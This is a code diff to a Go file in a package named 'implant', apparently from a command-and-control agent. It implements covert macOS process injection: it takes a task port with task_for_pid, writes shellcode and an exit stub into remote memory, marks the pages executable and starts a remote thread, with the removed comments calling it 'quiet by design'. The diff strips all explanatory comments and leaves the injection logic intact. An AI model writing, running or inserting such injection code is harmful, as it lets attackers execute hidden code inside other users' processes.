@@ -3,19 +3,19 @@
 
 package implant
 
-// rinject on macOS: task_for_pid → mach_vm_allocate (RW) → write
-// shellcode + exit stub → mach_vm_protect (RX) → thread_create_running.
-//
-// The exit stub is appended so shellcode that returns ends cleanly via
-// exit(0) instead of jumping through an uninitialized LR.
-//
-// Quiet by design: no report on success, errors only.
-//
-// Requirements on the target (see docs/RINJECT_NOTES.md):
-//   - same uid or root for task_for_pid
-//   - not a platform/SIP-protected binary
-//   - permissive enough code signing to execute injected RX pages
-//     (e.g. an ad-hoc signed dev binary with get-task-allow)
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 /*
 #cgo LDFLAGS: -framework Foundation
@@ -87,29 +87,29 @@ import (
 )
 
 const (
-	rinjectDarwinStackPages = 16 // 64 KiB remote stack
+	rinjectDarwinStackPages = 16
 	rinjectDarwinPageAlign  = 0x4000
 )
 
-// rinjectExitStubDarwin returns exit(0) bytes for the agent's arch.
-// Reached only when the injected shellcode returns.
+
+
 func rinjectExitStubDarwin() []byte {
 	if runtime.GOARCH == "arm64" {
 		return []byte{
-			0x00, 0x00, 0x80, 0xd2, // mov x0, #0
-			0x30, 0x00, 0x80, 0xd2, // mov x16, #1 (SYS_exit)
-			0x01, 0x00, 0x00, 0xd4, // svc #0
+			0x00, 0x00, 0x80, 0xd2,
+			0x30, 0x00, 0x80, 0xd2,
+			0x01, 0x00, 0x00, 0xd4,
 		}
 	}
 	return []byte{
-		0x31, 0xff,                   // xor edi, edi
-		0xb8, 0x01, 0x00, 0x00, 0x20, // mov eax, 0x2000001 (SYS_exit)
-		0x0f, 0x05,                   // syscall
+		0x31, 0xff,
+		0xb8, 0x01, 0x00, 0x00, 0x20,
+		0x0f, 0x05,
 	}
 }
 
 func rinjectInject(pid int, sc []byte) (string, error) {
-	// ---- 0. verify target architecture (before touching the target) ----
+
 	var pathBuf [4096]C.char
 	targetPath := ""
 	if n := C.rin_pid_path(C.int(pid), &pathBuf[0], C.int(len(pathBuf))); n > 0 {
@@ -121,7 +121,7 @@ func rinjectInject(pid int, sc []byte) (string, error) {
 			arch, runtime.GOARCH)
 	}
 
-	// ---- 1. task port ----
+
 	var task C.mach_port_t
 	if kr := C.rin_task_for_pid(C.int(pid), &task); kr != C.KERN_SUCCESS {
 		return "", fmt.Errorf(
@@ -129,7 +129,7 @@ func rinjectInject(pid int, sc []byte) (string, error) {
 			kr)
 	}
 
-	// ---- 2. shellcode + exit stub in one RW allocation ----
+
 	stub := rinjectExitStubDarwin()
 	code := make([]byte, 0, len(sc)+len(stub))
 	code = append(code, sc...)
@@ -142,7 +142,7 @@ func rinjectInject(pid int, sc []byte) (string, error) {
 	}
 	stubAddr := uint64(remoteCode) + uint64(len(sc))
 
-	// ---- 3. remote stack ----
+
 	stackSize := uint64(rinjectDarwinStackPages) * 0x1000
 	var remoteStack C.uint64_t
 	if kr := C.rin_remote_alloc(task, &remoteStack, C.uint64_t(stackSize)); kr != C.KERN_SUCCESS {
@@ -150,7 +150,7 @@ func rinjectInject(pid int, sc []byte) (string, error) {
 	}
 	stackTop := uint64(remoteStack) + stackSize - 0x100
 
-	// ---- 4. write, then flip to RX ----
+
 	if kr := C.rin_remote_write(task, remoteCode, unsafe.Pointer(&code[0]), C.uint64_t(len(code))); kr != C.KERN_SUCCESS {
 		return "", fmt.Errorf("rinject: remote write (kr=%d)", kr)
 	}
@@ -158,7 +158,7 @@ func rinjectInject(pid int, sc []byte) (string, error) {
 		return "", fmt.Errorf("rinject: remote protect RX (kr=%d)", kr)
 	}
 
-	// ---- 5. create the remote thread ----
+
 	var thread C.thread_t
 	if kr := C.rin_remote_thread(task, remoteCode, C.uint64_t(stubAddr), C.uint64_t(stackTop), &thread); kr != C.KERN_SUCCESS {
 		return "", fmt.Errorf("rinject: thread_create_running (kr=%d)", kr)
